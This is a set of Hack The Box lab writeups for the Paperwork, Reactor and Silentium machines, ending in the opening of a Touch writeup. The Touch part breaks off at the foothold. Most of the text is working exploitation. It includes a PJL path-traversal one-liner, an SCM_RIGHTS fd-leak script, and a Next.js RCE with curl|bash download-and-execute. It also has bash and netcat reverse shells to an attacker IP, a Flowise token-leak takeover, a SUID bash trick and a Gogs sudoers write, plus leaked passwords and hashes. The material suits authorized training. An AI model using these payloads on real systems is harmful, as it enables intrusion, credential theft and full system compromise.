+python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",9100));s.settimeout(5);s.send(b"\x1b%-12345X@PJL FSUPLOAD NAME=\"0:/../../../../../../home/archivist/.ssh/authorized_keys\"\r\n\x1b%-12345X");print(s.recv(4096).decode(errors="ignore"))'
+# SIZE=93
+# ssh-ed25519 AAAA...haems@haems
+```
+
+### 5.6 Log in as archivist
+
+**Gotcha I hit:** I first ran `ssh` from *inside* the box (prompt was still `lp@paperwork`), where `archivist_key` doesn't exist. SSH runs from the **attacker** machine. From Kali:
+
+```bash
+cd ~/Desktop/htb/paperwork      # where archivist_key lives
+ssh -i archivist_key archivist@paperwork.htb
+```
+
+```
+archivist@paperwork:~$ cat user.txt
+[REDACTED]
+```
+
+This also *retroactively proved* the 9100 service runs as archivist — only archivist could write archivist's `authorized_keys`.
+
+---
+
+## 6. Privesc to `root`: SCM_RIGHTS fd leak + password reuse
+
+### 6.1 Finding the real service (another wrong assumption corrected)
+
+As archivist, better recon:
+
+```bash
+ss -tlnp | grep 1337
+ps aux | grep -iE '1337|python' | grep -v grep
+```
+
+```
+127.0.0.1:1337 LISTEN                         # still blank owner (root)
+root  974  python3 /root/staging/CorpoSite/app.py
+root 1416  python3 /usr/bin/paperwork-daemon   # <- theme match, root
+```
+
+`/usr/bin/paperwork-daemon` is world-readable (started as `python3 /usr/bin/paperwork-daemon`, so it's a script):
+
+```bash
+cat /usr/bin/paperwork-daemon
+```
+
+**The assumption that was wrong:** I'd been treating the target as "TCP 1337." The source shows the daemon actually listens on a **Unix domain socket**, not TCP:
+
+```python
+socket_path = "/run/paperwork/mgmt.sock"
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.bind(socket_path)
+os.chmod(socket_path, 0o660)
+os.chown(socket_path, 0, 1000)   # owner root, GROUP gid 1000 = archivist
+```
+
+The `chown ... 1000` deliberately grants the **archivist group** access. (The TCP `1337` listener is a *different* root process — didn't need it.)
+
+### 6.2 What the daemon does
+
+```python
+admin_fd = os.open("/etc/paperwork/admin_pins.conf", os.O_RDONLY)   # opened AS ROOT at startup
+LOG_PATH = "/home/archivist/printer/logs/commands.log"
+
+def scan_for_malice():
+    with open(LOG_PATH) as f:
+        content = f.read().upper()
+        return any(t in content for t in ["FSQUERY", "FSUPLOAD", "FSDOWNLOAD"])
+
+def trigger_lockdown(conn):
+    log_fd = os.open(LOG_PATH, os.O_RDONLY)
+    evidence_bundle = array.array("i", [log_fd, admin_fd])
+    msg = b"ALERT: SECURITY_VIOLATION. FORENSIC_CONTEXT_ATTACHED."
+    conn.sendmsg([msg], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, evidence_bundle)])
+    ...
+
+# on connect:
+if scan_for_malice(): trigger_lockdown(conn)
+else: <return a signed SYSTEM_CLEAN token = sha256("SYSTEM_CLEAN:" + secret)>
+```
+
+The vulnerability:
+
+- `admin_fd` is an fd to a **root-only** file (`/etc/paperwork/admin_pins.conf`, holds `ADMIN_PASSWORD=...`), opened by the root process.
+- `SCM_RIGHTS` is the Unix mechanism for **passing an open file descriptor across a socket**. The kernel does **not** re-check permissions on the receiving side — a passed fd carries the access the *sender* had.
+- `trigger_lockdown` sends me that root-opened fd. So I inherit root's read on the admin file.
+- The branch that leaks it fires when `scan_for_malice()` returns True — and that just checks **my own log** (`~/printer/logs/commands.log`) for PJL FS keywords, which I fully control.
+
+### 6.3 Exploit
+
+Confirm access to the socket:
+
+```bash
+ls -la /run/paperwork/mgmt.sock
+# srw-rw---- 1 root archivist ... mgmt.sock
+id
+# uid=1000(archivist) gid=1000(archivist) groups=1000(archivist)   -> group match, I can connect
+```
+
+Guarantee the trigger fires, then receive the fds:
+
+```bash
+echo "FSUPLOAD trigger" >> /home/archivist/printer/logs/commands.log
+
+cat > /tmp/getpin.py << 'EOF'
+import socket, array, os
+sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+sock.connect("/run/paperwork/mgmt.sock")
+fds = array.array("i")
+msg, ancdata, flags, addr = sock.recvmsg(4096, socket.CMSG_LEN(2 * fds.itemsize))
+print("msg:", msg)
+for level, typ, data in ancdata:
+    if level == socket.SOL_SOCKET and typ == socket.SCM_RIGHTS:
+        fds.frombytes(data[:len(data) - (len(data) % fds.itemsize)])
+print("received fds:", list(fds))
+for fd in fds:
+    try:
+        content = os.pread(fd, 4096, 0)
+        print(f"--- fd {fd} ---")
+        print(content.decode(errors="ignore"))
+    except Exception as e:
+        print(f"fd {fd} read error: {e}")
+EOF
+python3 /tmp/getpin.py
+```
+
+Output:
+
+```
+msg: b'ALERT: SECURITY_VIOLATION. FORENSIC_CONTEXT_ATTACHED.'
+received fds: [4, 5]
+--- fd 4 ---   (my command log — the "forensic evidence")
+...
+--- fd 5 ---
+ADMIN_PASSWORD=[REDACTED]
+```
+
+fd 5 is the root-only `/etc/paperwork/admin_pins.conf`, leaked as an open descriptor.
+
+### 6.4 Root via password reuse
+
+The admin password turned out to be reused as root's own password:
+
+```bash
+su -
+# Password: [REDACTED]
+root@paperwork:~# cat root.txt
+[REDACTED]
+```
+
+(If `su -` hadn't worked, the fallbacks were: the CorpoSite web app on 1337 as a root-run admin panel, or forging a `sha256("SYSTEM_CLEAN:" + secret)` token the daemon's clean-branch hinted at.)
+
+---
+
+## 7. Full chain summary
+
+| Stage | As | Vuln | Primitive | Result |
+|------|-----|------|-----------|--------|
+| 1 | remote | LPD `J`-field command injection (`shell=True`) | reverse shell | `lp` |
+| 2 | `lp` | PJL `_translate()` path traversal (no `../` filtering) | `FSDOWNLOAD` write of `authorized_keys` | `archivist` |
+| 3 | `archivist` | `SCM_RIGHTS` fd leak from root daemon | receive root-opened fd, read admin pin | `root` (via password reuse) |
+
+---
+
+## 8. Lessons / takeaways
+
+- **`shell=True` + string interpolation of any external input = command injection.** The LPD `J` field was "just a label" in 1990; the implementation made it shell input.
+- **Path traversal is about the *resolved* path.** Stripping a volume prefix and flipping slashes isn't sanitisation; you must confirm the final normalised path stays inside the intended root.
+- **`SCM_RIGHTS` bypasses permission checks on the receiver.** A privileged process passing an fd to a less-privileged one hands over its access to whatever that fd points at — the kernel does not re-validate. Never pass fds to root-only resources across a boundary you don't fully trust.
+- **Credential reuse across a privilege boundary** turned an info-leak (an admin config value) into full root.
+- **Fingerprint, don't assume.** Two of my working assumptions (9100 = PJL owned by archivist; 1337 = the root target) needed correcting against the box — one was confirmed by probe, one was flat wrong (Unix socket, not TCP). Reading each service's source before exploiting it caught a regex arg-order bug and a file-mode question before they wasted time.
+
+
+# Reactor — Hack The Box Writeup
+
+- **Machine:** Reactor
+- **OS:** Linux (Ubuntu)
+- **Difficulty:** Easy
+- **Theme:** ReactorWatch Core Monitoring System — Nuclear Dynamics Corp.
+
+> **Note on IPs:** HTB re-assigns the target IP on every spawn, so the target
+> appears as `10.129.31.18`, `10.129.31.160`, `10.129.12.203`, and
+> `10.129.245.214` at different points below. The attacker (tun0) IP also
+> changed between sessions (`10.10.15.113` → `10.10.17.113`). Always substitute
+> the **current** target IP and your **current** `tun0` IP.
+>
+> Check your attacker IP any time with:
+> ```bash
+> ip addr show tun0
+> ```
+
+---
+
+## 0. Summary — Kill Chain
+
+| Stage | Vector | Result |
+|-------|--------|--------|
+| Recon | `nmap` | SSH (22) + Next.js app (3000) |
+| Foothold | CVE-2025-55182 (Next.js RCE) | Reverse shell as `node` |
+| Loot | SQLite DB dump | MD5 hashes for `admin` + `engineer` |
+| User | Crack hash → SSH password reuse | Shell as `engineer` + `user.txt` |
+| Root | Root-owned Node `--inspect` debugger on `127.0.0.1:9229` | SUID bash → root + `root.txt` |
+
+**Flags**
+- `user.txt` → `6ed52a9807e3cee2e86da7b6aaab0f1d`
+- `root.txt` → `8020630cb88b8e172e409c5d2f3dd761`
+
+---
+
+## 1. Enumeration
+
+### 1.1 Initial port scan
+
+First scan (quick, default scripts, no version detection):
+
+```bash
+nmap -sC -sT -T4 10.129.31.18 -Pn
+```
+
+Result:
+
+```
+PORT     STATE SERVICE
+22/tcp   open  ssh
+3000/tcp open  ppp
+```
+
+> **Trap:** Without `-sV`, nmap only *guesses* the service from the port number
+> in `nmap-services`. Port 3000's default label is `ppp`, but that is almost
+> never what is really running — 3000 is a very common **web app** port
+> (Node.js, Grafana, Gitea, etc.). Do **not** conclude "no web server."
+
+### 1.2 Service/version detection
+
+Re-ran with version detection to identify what port 3000 really is:
+
+```bash
+nmap --min-rate 5000 -sC -sV 10.129.31.160
+```
+
+Key findings:
+
+```
+22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.16
+3000/tcp open  ppp?    (HTTP)
+          X-Powered-By: Next.js
+          Vary: RSC, Next-Router-State-Tree, Next-Router-Prefetch, ...
+          x-nextjs-cache / x-nextjs-prerender / x-nextjs-stale-time
+```
+
+So port 3000 is an **HTTP** service powered by **Next.js** (App Router / React
+Server Components — headers indicate Next.js 13+).
+
+### 1.3 Confirming the service manually
+
+```bash
+curl -i http://10.129.31.18:3000
+```
+
+### 1.4 Identifying the exact Next.js version
+
+The `ps aux` output later confirmed it outright:
+
+```
+node ... next-server (v15.0.3)
+```
+
+Other techniques to fingerprint the version remotely (useful when `ps` isn't
+available yet):
+
+```bash
+# Pull framework chunks and grep for version-like strings
+curl -s http://TARGET:3000/_next/static/chunks/webpack-*.js -o webpack.js
+grep -aoE "[0-9]+\.[0-9]+\.[0-9]+" webpack.js | sort -u
+
+# Try source maps (if not stripped — leak full node_modules/next paths)
+curl -s http://TARGET:3000/_next/static/chunks/<chunk>.js.map | grep -i version
+```
+
+**Version: Next.js 15.0.3** → vulnerable to **CVE-2025-55182**.
+
+---
+
+## 2. Foothold — CVE-2025-55182 (Next.js RCE)
+
+### 2.1 Payload setup
+
+The exploit achieves remote code execution and is told to run a command on the
+target. We used the classic **download-and-execute** pattern: the target pulls a
+script from our machine and pipes it to bash.
+
+**`s.sh`** (reverse shell — the ONLY thing that belongs in this file):
+
+```bash
+#!/bin/bash
+bash -i >& /dev/tcp/10.10.17.113/9001 0>&1
+```
+
+Create it safely from the terminal (avoids nano paste mistakes):
+
+```bash
+printf '#!/bin/bash\nbash -i >& /dev/tcp/10.10.17.113/9001 0>&1\n' > s.sh
+cat s.sh   # verify it contains exactly two lines
+```
+
+### 2.2 Three terminals (all must stay alive)
+
+**Terminal 1 — listener** (catches the reverse shell):
+
+```bash
+nc -lvnp 9001
+```
+
+**Terminal 2 — HTTP server** (serves `s.sh`; run from the folder containing it):
+
+```bash
+cd ~/Downloads
+sudo python3 -m http.server 80
+```
+
+> Sanity check before firing — confirm the file is actually served:
+> ```bash
+> curl http://10.10.17.113/s.sh
+> ```
+
+**Terminal 3 — fire the exploit:**
+
+```bash
+sudo python3 cve-2025-55182.py -t http://10.129.245.214:3000/ -c "curl http://10.10.17.113/s.sh|bash"
+```
+
+### 2.3 Command breakdown
+
+| Part | Meaning |
+|------|---------|
+| `sudo python3 cve-2025-55182.py` | Run the PoC exploit locally |
+| `-t http://10.129.245.214:3000/` | **Target** — the Next.js app (victim) |
+| `-c "curl http://10.10.17.113/s.sh\|bash"` | Command run **on the target** after RCE |
+| ↳ `curl http://10.10.17.113/s.sh` | Target downloads `s.sh` from **our** box |
+| ↳ `\| bash` | Pipe the script straight into bash and run it |
+
+> Two IPs, two roles:
+> `10.129.245.214:3000` = victim (exploit lands here).
+> `10.10.17.113` = us (target pulls payload from here + shell connects back here).
+> Two separate services on our box: **port 80** (http.server, delivers the file)
+> and **port 9001** (nc, catches the shell).
+
+### 2.4 Shell caught
+
+```
+listening on [any] 9001 ...
+connect to [10.10.17.113] from (UNKNOWN) [10.129.245.214] 43302
+bash: cannot set terminal process group (1390): Inappropriate ioctl for device
+bash: no job control in this shell
+node@reactor:/opt/reactor-app$
+```
+
+Foothold obtained as the **`node`** service account.
+
+### 2.5 Stabilize the shell
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z to background
+stty raw -echo; fg
+# press Enter twice
+export TERM=xterm
+```
+
+---
+
+## 3. Loot — Database Credentials
+
+In the app directory (`/opt/reactor-app`) there was a SQLite database.
+
+```bash
+which sqlite3          # /usr/bin/sqlite3
+sqlite3 reactor.db .dump
+```
+
+Relevant output:
+
+```sql
+CREATE TABLE users (id, username, password_hash, role, email);
+INSERT INTO users VALUES(1,'admin','a203b22191d744a4e70ada5c101b17b8','administrator','admin@reactor.htb');
+INSERT INTO users VALUES(2,'engineer','39d97110eafe2a9a68639812cd271e8e','operator','engineer@reactor.htb');
+```
+
+Two **32-hex, unsalted** hashes → **raw MD5**.
+
+```bash
+echo '39d97110eafe2a9a68639812cd271e8e' > hashes.txt
+hashid 39d97110eafe2a9a68639812cd271e8e
+```
+
+### 3.1 Crack the engineer hash
+
+```bash
+# hashcat (mode 0 = raw MD5)
+hashcat -m 0 hashes.txt /usr/share/wordlists/rockyou.txt
+
+# or John
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+
+# or quick online lookup: https://crackstation.net
+```
+
+The cracked `engineer` password is **reused** for the system account.
+
+---
+
+## 4. User
+
+Password reuse → log in over SSH as `engineer`:
+
+```bash
+ssh engineer@reactor.htb
+```
+
+```
+engineer@reactor:~$ cat user.txt
+6ed52a9807e3cee2e86da7b6aaab0f1d
+```
+
+✅ **user.txt = `6ed52a9807e3cee2e86da7b6aaab0f1d`**
+
+---
+
+## 5. Privilege Escalation Enumeration
+
+```bash
+sudo -l
+# Sorry, user engineer may not run sudo on reactor.   → dead end
+
+getcap -r / 2>/dev/null
+# (empty)                                             → dead end
+
+find / -perm -4000 -type f 2>/dev/null
+# chfn, umount, gpasswd, passwd, chsh, sudo,
+# fusermount3, newgrp, mount, su, dbus/polkit helpers → all STANDARD, dead end
+
+cat /etc/crontab
+# only stock run-parts hourly/daily/weekly/monthly    → dead end
+
+uname -a
+# Linux reactor 6.8.0-117-generic ... x86_64
+
+ss -tlnp
+# LISTEN 127.0.0.1:9229   <-- interesting, localhost only
+# LISTEN 0.0.0.0:22
+# LISTEN *:3000
+
+ps aux | grep -i node
+# root ... /usr/bin/node --inspect=127.0.0.1:9229 /opt/uptime-monitor/worker.js
+```
+
+**The finding:** a **root-owned** Node.js process running with
+`--inspect=127.0.0.1:9229`. That flag exposes the **Node debug inspector**,
+which lets anyone who can reach the port execute arbitrary JavaScript *inside
+that process* — i.e. **as root**. It's bound to localhost, but we're already on
+the box, so localhost is reachable.
+
+> **Takeaway:** always run `ss -tlnp` after a foothold and cross-reference
+> localhost-only ports with `ps aux` to see **who** owns them. Internal services
+> are often unauthenticated because the dev assumed "localhost = trusted."
+
+---
+
+## 6. Root — Node Inspector → SUID bash
+
+Attach the Node debugger to the root process:
+
+```bash
+node inspect 127.0.0.1:9229
+```
+
+Confirm we are executing as root, then create a SUID copy of bash:
+
+```javascript
+debug> exec("process.getuid()")
+0                                   // 0 = root — code here runs as root
+
+debug> exec("process.mainModule.require('child_process').execSync('cp /bin/bash /tmp/r00t && chmod +s /tmp/r00t')")
+Uint8Array(0)                       // empty buffer = success (cp/chmod print nothing)
+
+debug> .exit
+```
+
+**What this does:**
+- `process.getuid()` → `0` proves the debugged process is root.
+- `child_process.execSync(...)` runs a shell command **as root**:
+  - `cp /bin/bash /tmp/r00t` → root-owned copy of bash.
+  - `chmod +s /tmp/r00t` → set the **SUID bit** (binary runs as its owner, root).
+
+Run the SUID bash, preserving privileges:
+
+```bash
+/tmp/r00t -p
+```
+
+```
+r00t-5.2# id
+uid=1000(engineer) gid=1000(engineer) euid=0(root) egid=0(root) groups=0(root),...
+r00t-5.2# cat /root/root.txt
+8020630cb88b8e172e409c5d2f3dd761
+```
+
+> `-p` keeps the elevated `euid` (bash otherwise drops privileges when
+> `euid != uid`). **`euid=0` = root.**
+
+✅ **root.txt = `8020630cb88b8e172e409c5d2f3dd761`**
+
+---
+
+## 7. Lessons / Reusable Patterns
+
+1. **`nmap` SERVICE column is a guess without `-sV`.** Port 3000 "ppp" was
+   actually a Next.js web app. Always verify suspicious ports.
+2. **Fingerprint the framework version**, then map it to a CVE. The whole
+   "Reactor / Next.js" theme pointed at a known Next.js vuln.
+3. **`curl … | bash` needs a server on the other end.** Port 80 = delivery
+   (http.server), port 9001 = callback (nc). Two independent services.
+4. **Reverse shell one-liner:** `bash -i >& /dev/tcp/<IP>/<PORT> 0>&1` — needs
+   only bash; swap IP + port per engagement.
+5. **Stabilize shells** with `python3 -c 'import pty; pty.spawn("/bin/bash")'`
+   + `stty raw -echo; fg` + `export TERM=xterm`.
+6. **Hunt stored creds** after a foothold (DBs, `.env`, configs). **Credential
+   reuse** across app → system accounts is extremely common.
+7. **Enumerate localhost services** (`ss -tlnp` + `ps aux`). A root-owned
+   Node `--inspect` debugger = instant root code execution.
+8. **SUID-bash trick:** any root-level code execution →
+   `cp /bin/bash /tmp/r00t && chmod +s /tmp/r00t` → `/tmp/r00t -p` → root.
+
+
+# Silentium — Hack The Box Writeup
+
+| | |
+|---|---|
+| **Machine** | Silentium |
+| **OS** | Linux (Ubuntu 24.04.4 LTS) |
+| **Difficulty** | Easy |
+| **Hostname** | `silentium.htb` |
+| **Target IP** | `10.129.33.241` |
+| **Key CVEs** | CVE-2025-58434, CVE-2025-59528, CVE-2025-8110 |
+
+> Performed in an authorized Hack The Box lab environment. Flags below are from a personal session — redact them if you publish this writeup publicly.
+
+---
+
+## Summary
+
+The attack chain moves through three chained vulnerabilities:
+
+1. **CVE-2025-58434** — an unauthenticated Flowise password-reset token leak gives admin account takeover.
+2. **CVE-2025-59528** — an authenticated Flowise *CustomMCP* code-evaluation flaw yields RCE inside a Docker container.
+3. **CVE-2025-8110** — a Gogs symlink arbitrary-file-write (with Gogs running as root) is used to drop a sudoers rule and escalate to root.
+
+Lateral movement from the container to the host happens via credentials leaked in container environment variables, reused over SSH.
+
+---
+
+## 1. Enumeration
+
+### Port scan
+
+```bash
+nmap -sC -sV -p- --min-rate 5000 10.129.33.241 -oN nmap.txt
+```
+
+Only two ports are open:
+
+```
+22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu
+80/tcp open  http    nginx 1.24.0 (Ubuntu)
+|_http-title: Silentium | Institutional Capital & Lending Solutions
+```
+
+Port 80 redirects to `silentium.htb`, so add it to your hosts file:
+
+```bash
+echo "10.129.33.241 silentium.htb" | sudo tee -a /etc/hosts
+```
+
+### Virtual host discovery
+
+```bash
+gobuster vhost -u http://silentium.htb \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \
+  --append-domain -t 5 --timeout 30s
+```
+
+This reveals:
+
+```
+staging.silentium.htb   Status: 200 [Size: 3142]
+```
+
+> Tip: if you get a flood of `timeout occurred during the request` errors, lower the thread count (`-t 5`) and raise `--timeout`. HTB boxes are small VMs behind a VPN and can't keep up with 10+ parallel requests.
+
+Add the staging vhost too:
+
+```bash
+echo "10.129.33.241 staging.silentium.htb" | sudo tee -a /etc/hosts
+```
+
+`staging.silentium.htb` hosts **Flowise AI 3.0.5**.
+
+### Finding the username
+
+The main corporate site (`http://silentium.htb`) has a **Team / Leadership** section listing employees:
+
+- Marcus Thorne — Managing Director
+- **Ben — Head of Financial Systems**
+
+"Ben" listed with only a first name is the breadcrumb. Following the standard `firstname@domain` convention gives the candidate account:
+
+```
+ben@silentium.htb
+```
+
+---
+
+## 2. Initial Access — CVE-2025-58434 (Flowise Password Reset Token Leak)
+
+Flowise ≤ 3.0.5 has an unauthenticated password-reset flaw (`CWE-306`, CVSS 9.8). The `forgot-password` endpoint returns the password-reset `tempToken` **directly in the HTTP response** instead of emailing it. You never need access to the victim's inbox.
+
+### Step 1 — Leak the token
+
+```bash
+curl -i -X POST http://staging.silentium.htb/api/v1/account/forgot-password \
+  -H "Content-Type: application/json" \
+  -d '{"user":{"email":"ben@silentium.htb"}}'
+```
+
+Response (truncated):
+
+```json
+{"user":{"id":"e26c9d6c-...","name":"admin","email":"ben@silentium.htb",
+"credential":"$2a$05$...","tempToken":"vUGc9gVdmmmQk5h58K2OGk8ipcwCjwoaanb72aieFNA9Yo6cZlpMczyx5oS3G0Oq",
+"tokenExpiry":"2026-06-20T18:51:48.986Z","status":"active",...}}
+```
+
+The fact that it returns a user object (and not "user not found") also confirms `ben@silentium.htb` is a valid account.
+
+### Step 2 — Reset the password
+
+The reset endpoint expects the payload nested under `user` **and** including the email so the DB lookup succeeds. A flat payload (or one missing the email) fails with `Transaction is not started yet...` because the user lookup never happens and Gogs tries to roll back a transaction it never opened.
+
+The token is short-lived, so chain the two calls quickly:
+
+```bash
+curl -i -X POST http://staging.silentium.htb/api/v1/account/reset-password \
+  -H "Content-Type: application/json" \
+  -d '{"user":{"email":"ben@silentium.htb","tempToken":"<FRESH_TOKEN>","password":"Hacked123!"}}'
+```
+
+A successful response returns the user object with `"tempToken":""` and `"tokenExpiry":null` — the token was consumed and the password is now `Hacked123!`.
+
+Log into the Flowise dashboard at `http://staging.silentium.htb` as `ben@silentium.htb` / `Hacked123!`.
+
+---
+
+## 3. RCE — CVE-2025-59528 (Flowise CustomMCP Code Evaluation)
+
+Once authenticated as admin, the `/api/v1/node-load-method/customMCP` endpoint evaluates the `mcpServerConfig` string inside the Node.js runtime without sandboxing. An Immediately-Invoked Function Expression (IIFE) lets you execute arbitrary commands.
+
+Grab the API key (or JWT bearer) from the dashboard settings, then:
+
+**Start a listener:**
+
+```bash
+sudo nc -lvnp 443
+```
+
+**Fire the payload** (substitute your VPN IP from `ip a show tun0`):
+
+```bash
+curl -s -X POST http://staging.silentium.htb/api/v1/node-load-method/customMCP \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer <API_KEY>" \
+  -d '{"loadMethod":"listActions","inputs":{"mcpServerConfig":"({x:(()=>{process.mainModule.require(\"child_process\").exec(\"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.10.17.113 443 >/tmp/f\");return 1;})()})"}}'
+```
+
+The curl returns `[{"label":"No Available Actions",...}]` — that's expected. The IIFE executes as a side effect during config parsing, and the reverse shell lands on your listener.
+
+```
+connect to [10.10.17.113] from (UNKNOWN) [10.129.33.241] 35589
+/ #
+```
+
+You land as **root inside the Flowise Docker container** (Alpine-based).
+
+---
+
+## 4. Container Escape — Environment Variable Credential Leak
+
+Inside the container, dump the environment:
+
+```sh
+env
+```
+
+Notable leaked values:
+
+```
+FLOWISE_USERNAME=ben
+FLOWISE_PASSWORD=F1l3_d0ck3r
+SMTP_PASSWORD=r04D!!_R4ge
+SENDER_EMAIL=ben@silentium.htb
+JWT_AUTH_TOKEN_SECRET=AABBCCDD...
+```
+
+The container credentials are reused on the host. SSH in as `ben`:
+
+```bash
+ssh ben@silentium.htb
+# password: F1l3_d0ck3r
+```
+
+### User flag
+
+```bash
+cat ~/user.txt
+# 7bb35e6c2420b07f16fffed6f3e0df89
+```
+
+---
+
+## 5. Privilege Escalation — CVE-2025-8110 (Gogs Symlink Arbitrary Write)
+
+### Enumeration
+
+```bash
+ss -tlnp
+ps -eo user,pid,cmd | grep -i gogs
+```
+
+Findings:
+
+- `127.0.0.1:3000` → **Flowise** (a second instance, docker-proxied; serves an SPA that returns its `index.html` for unknown paths)
+- `127.0.0.1:3001` → **Gogs**, and the process runs as **root**:
+
+```
+root  1506  /opt/gogs/gogs/gogs web
+```
+
+> Gotcha: a `git clone` against port **3000** fails with `info/refs not valid: is this a git repository?` because that port is Flowise returning HTML, not Gogs. Use **3001**.
+
+Gogs ≤ 0.13.0 is vulnerable to **CVE-2025-8110**: the content-update API follows symlinks committed to a repo, so updating a symlinked path writes through it to an arbitrary location — as the (root) Gogs process.
+
+### Set up the tunnel and register
+
+Forward the Gogs web UI to your attacking box (run on Kali):
+
+```bash
+ssh -L 8080:127.0.0.1:3001 ben@silentium.htb
+```
+
+Browse `http://127.0.0.1:8080`, **register a user**, then **User Settings → Applications → Generate New Token** (copy it once — it's only shown once). Create and initialize a repository.
+
+### Plant the malicious symlink
+
+The git/curl work can be done directly on the host (Gogs is local on `:3001`). Replace the username/repo/password with your own:
+
+```bash
+git config --global user.email "x@x.com"
+git config --global user.name "x"
+
+git clone http://haems:12345678@127.0.0.1:3001/haems/pwn.git
+cd pwn
+ln -s /etc/sudoers.d/ben malicious_link
+git add malicious_link
+git commit -m "x"
+git push origin master
+```
+
+The push creates the symlink as a `120000` (symlink) git object pointing at `/etc/sudoers.d/ben`.
+
+### Trigger the write
+
+Encode the sudoers rule (the trailing newline matters for parsing):
+
+```bash
+printf 'ben ALL=(ALL) NOPASSWD: ALL\n' | base64
+# YmVuIEFMTD0oQUxMKSBOT1BBU1NXRDogQUxMCg==
+```
+
+PUT new content to the symlinked path — Gogs follows it and writes to `/etc/sudoers.d/ben` as root:
+
+```bash
+curl -X PUT http://127.0.0.1:3001/api/v1/repos/haems/pwn/contents/malicious_link \
+  -H "Authorization: token 1243bb0f16a0989b52772661c513151b7bc30302" \
+  -H "Content-Type: application/json" \
+  -d '{"message":"x","content":"YmVuIEFMTD0oQUxMKSBOT1BBU1NXRDogQUxMCg=="}'
+```
+
+Success response confirms the symlink target:
+
+```json
+{"content":{"type":"symlink","target":"/etc/sudoers.d/ben","size":18,...}}
+```
+
+### Root
+
+```bash
+sudo id
+# uid=0(root) gid=0(root) groups=0(root)
+
+sudo cat /root/root.txt
+# d6d38d8917330728a4f379b9fba4a856
+```
+
+The `NOPASSWD` rule means `sudo` never prompts. **Machine owned.**
+
+---
+
+## Flags
+
+| Flag | Value |
+|---|---|
+| User | `7bb35e6c2420b07f16fffed6f3e0df89` |
+| Root | `d6d38d8917330728a4f379b9fba4a856` |
+
+---
+
+## Credentials Collected
+
+| Service | Username | Secret |
+|---|---|---|
+| Flowise (reset) | `ben@silentium.htb` | `Hacked123!` (attacker-set) |
+| Container env | `ben` | `F1l3_d0ck3r` |
+| SMTP | `test` | `r04D!!_R4ge` |
+
+---
+
+## Key Takeaways
+
+- **Don't return secrets in API responses.** CVE-2025-58434 is a textbook case — reset tokens must be delivered only via the registered email channel, never echoed back to the caller.
+- **Never `eval` user-controlled config.** The CustomMCP RCE is unsandboxed evaluation of attacker input in the Node runtime.
+- **Container env vars are not a secret store.** Anyone with code execution in the container reads them instantly; the host SSH password sat in plaintext in `env`.
+- **Don't run network services as root.** Gogs as root turned a file-write bug into a full root compromise.
+- **Operational note:** placeholders like `<LHOST>`, `<TOKEN>`, and `<BASE64>` in commands are fill-in slots — never paste them literally. Several steps here failed purely from un-substituted placeholders.
+
+---
+
+## CVE References
+
+- **CVE-2025-58434** — Flowise unauthenticated password-reset token disclosure (GHSA-wgpv-6j63-x5ph). Fixed in 3.0.6.
+- **CVE-2025-59528** — Flowise CustomMCP insecure code evaluation → RCE.
+- **CVE-2025-8110** — Gogs symlink arbitrary file write.
+
+## Tools Used
+
+`nmap`, `gobuster`, `curl`, `git`, `netcat`, `ssh`
+
+
+# Hack The Box — Touch — Full Writeup
+
+> **Target:** `touch.htb` (10.129.231.10 — IP changed across resets)
+> **OS:** Windows
+> **Difficulty:** Easy
+> **Season:** 12
+> **Attacker (tun0):** 10.10.14.86
+
+| Flag | Value |
+|------|-------|
+| user.txt | `5577366818039b619d804a222a4d7622` |
+| root.txt | `136fee43a9b721b905385a70c3ef126c` |
+
+**Attack chain (TL;DR)**
+
+```
+Nexion DeviceHub (8443) leaks device serial pre-auth
+        │  serial == admin password
+        ▼
+DeviceHub dashboard exposes KioskUser creds (behind cosmetic "show/hide")
+        │  RDP as KioskUser
+        ▼
+Kiosk breakout: power off backends → WinForms error dialog → browser → Save As → cmd.exe   == USER
+        │
+        ▼
+Enum: KioskUser is in custom "Printer Administrators" group + creds in C:\ProgramData
+        │
+        ├── Path A: writable plugins\ folder → drop .NET plugin DLL (runs as SYSTEM)
+        └── Path B: MySQL root creds → lib_mysqludf_sys UDF → sys_exec as SYSTEM     == ROOT
+```
+
+---
+
+## 1. Initial Setup — /etc/hosts
+
+After spawning the box you get a target IP (e.g. `10.129.231.10`). Map the domain/subdomains to it:
+
+```bash
+sudo nano /etc/hosts
+# add:
+10.129.231.10   touch.htb
+```
+
+> **Note:** The machine was reset several times during this engagement, and the IP changes every spawn
+> (`10.129.230.149 → 10.129.230.12 → 10.129.234.95 → 10.129.234.108 → 10.129.231.10`).
+> Every reset wipes your foothold and needs the `/etc/hosts` entry updated. **Lock onto one instance and finish on it.**
+
+---
+
+## 2. Reconnaissance
+
+### 2.1 Nmap
+
+```bash
+sudo nmap -sC -sV -oA touch 10.129.231.10
+```
+
+Open ports:
+
+| Port | Service |
+|------|---------|
+| 135  | MSRPC |
+| 3389 | RDP |
+| 5985 | WinRM |
+| 8443 | HTTP — Nexion DocReader DeviceHub DH-100 (Gate B7) |
+
+### 2.2 Web content discovery (feroxbuster)
+
+```bash
+feroxbuster -u http://10.129.231.10:8443/ -k
+```
+
+- `-k` / `--insecure` → skip TLS cert validation (self-signed certs on HTB)
+- No `-w` → uses the default `raft-medium-directories.txt` wordlist
+
+Interesting results:
+
+| Code | Path | Meaning |
+|------|------|---------|
+| 403  | `/api` | exists, access restricted — enumerate sub-paths |
+| 200  | `/login` | login page (Nexion DeviceHub) |
+| 200  | `/css/style.css`, `/favicon.svg` | static assets |
+| 400  | `/error%1F_log` | noise (injected control char), ignore |
+
+> The app returns **302** for not-found paths, which feroxbuster auto-filters ("Auto-filtering found 404-like response").
+
+---
+
+## 3. Foothold — Nexion DeviceHub
+
+### 3.1 Serial-as-password (pre-auth info disclosure)
+
+The DeviceHub appliance on `:8443` publishes its own **device serial** to anyone who asks, *before authentication*
+(via the `/api` endpoints). That serial doubles as the **admin login password**.
+
